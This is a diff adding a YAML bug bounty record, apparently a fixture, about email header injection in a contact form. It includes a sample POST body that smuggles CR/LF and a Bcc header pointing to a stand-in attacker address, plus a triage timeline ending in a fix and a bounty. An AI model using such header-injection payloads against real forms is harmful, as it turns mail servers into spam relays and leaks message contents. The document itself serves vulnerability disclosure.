@@ -1,0 +1,43 @@
+id: BRM-264
+title: "Email header injection in the contact form (regression after the latest release)"
+vulnerability_information: |
+  Email header injection in the contact form (regression after the latest release).
+
+  ```
+  POST {{base_url}}/api/Feedbacks
+  {"comment":"hi\r\nBcc: list@attacker.example","rating":5}
+  ```
+
+  The support notification is also delivered to the injected Bcc.
+
+  Severity: medium. Repro'd twice on fresh accounts.
+impact: |
+  Abuse of Bramble's mail server for spam.
+timeline:
+  - after: 2h
+    by: team
+    do: comment
+    message: Thanks for the clear write-up. Reproducing.
+  - after: 6h
+    by: team
+    do: comment
+    internal: true
+    message: "Repro'd on prod with test accounts. Valid."
+  - after: 1h
+    by: team
+    do: state
+    state: triaged
+    message: "Triaged; the fix is being worked on."
+  - after: 10m
+    by: team
+    do: severity
+    rating: medium
+  - after: 2d
+    by: team
+    do: state
+    state: resolved
+    message: Header values are stripped of CR/LF.
+  - after: 1h
+    by: team
+    do: bounty
+    amount: 500
